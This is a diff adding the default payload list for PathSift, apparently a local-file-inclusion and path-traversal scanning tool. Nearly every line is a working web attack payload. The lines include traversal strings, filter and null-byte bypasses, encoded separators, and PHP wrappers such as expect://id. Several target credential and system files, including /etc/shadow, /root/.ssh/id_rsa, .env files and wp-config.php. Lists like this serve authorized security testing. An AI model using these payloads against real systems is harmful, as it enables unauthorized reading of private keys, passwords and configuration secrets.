@@ -1,0 +1,107 @@
+# PathSift - Default LFI & Path Traversal Payloads
+# Lines starting with # are comments and are ignored.
+# One payload per line.
+# These are used in addition to, or can be replaced by, --payloads <file>
+
+# ── Linux: /etc/passwd (most reliable LFI indicator) ──
+../etc/passwd
+../../etc/passwd
+../../../etc/passwd
+../../../../etc/passwd
+../../../../../etc/passwd
+../../../../../../etc/passwd
+../../../../../../../etc/passwd
+../../../../../../../../etc/passwd
+../../../../../../../../../etc/passwd
+../../../../../../../../../../etc/passwd
+
+# ── Linux absolute paths ──
+/etc/passwd
+/etc/shadow
+/etc/hosts
+/etc/hostname
+/etc/issue
+/etc/os-release
+/proc/self/environ
+/proc/version
+/proc/self/cmdline
+/proc/self/status
+/proc/net/tcp
+/var/log/apache2/access.log
+/var/log/apache2/error.log
+/var/log/nginx/access.log
+/var/log/auth.log
+
+# ── Filter bypass: double slash ──
+....//etc/passwd
+....//....//etc/passwd
+..././etc/passwd
+..././..././etc/passwd
+
+# ── Filter bypass: backslash mix ──
+..\../etc/passwd
+..\/etc/passwd
+
+# ── Windows paths ──
+..\windows\win.ini
+..\..\windows\win.ini
+..\..\..\windows\win.ini
+../../../../windows/win.ini
+../../../../../windows/win.ini
+c:\windows\win.ini
+c:/windows/win.ini
+/c:/windows/win.ini
+\windows\win.ini
+..\windows\system32\drivers\etc\hosts
+..\..\windows\system32\drivers\etc\hosts
+
+# ── Windows absolute ──
+c:\boot.ini
+c:/boot.ini
+c:\windows\system.ini
+c:/windows/system.ini
+c:\windows\php.ini
+c:\inetpub\wwwroot\web.config
+
+# ── Null-byte extension bypass (legacy PHP/CGI) ──
+../etc/passwd%00
+../etc/passwd%00.php
+../etc/passwd%00.jpg
+../etc/passwd%00.html
+../../etc/passwd%00.php
+../../../etc/passwd%00
+
+# ── PHP wrappers ──
+php://filter/convert.base64-encode/resource=index.php
+php://filter/read=convert.base64-encode/resource=index.php
+php://filter/convert.base64-encode/resource=../index.php
+php://filter/convert.base64-encode/resource=../../index.php
+php://filter/convert.base64-encode/resource=/etc/passwd
+php://input
+expect://id
+
+# ── Encoded separators (handled by encoding engine, but also test raw) ──
+..%2Fetc%2Fpasswd
+..%2F..%2Fetc%2Fpasswd
+..%2F..%2F..%2Fetc%2Fpasswd
+..%252Fetc%252Fpasswd
+..%252F..%252Fetc%252Fpasswd
+
+# ── Unicode / overlong encoding ──
+..%c0%afetc%c0%afpasswd
+..%c1%9cetc%c1%9cpasswd
+
+# ── Extra traversal targets ──
+/etc/crontab
+/etc/fstab
+/home/www/.bash_history
+/root/.bash_history
+/root/.ssh/id_rsa
+/home/user/.ssh/id_rsa
+/var/www/html/.env
+/app/.env
+/.env
+/config.php
+/config/config.php
+/wp-config.php
+/configuration.php
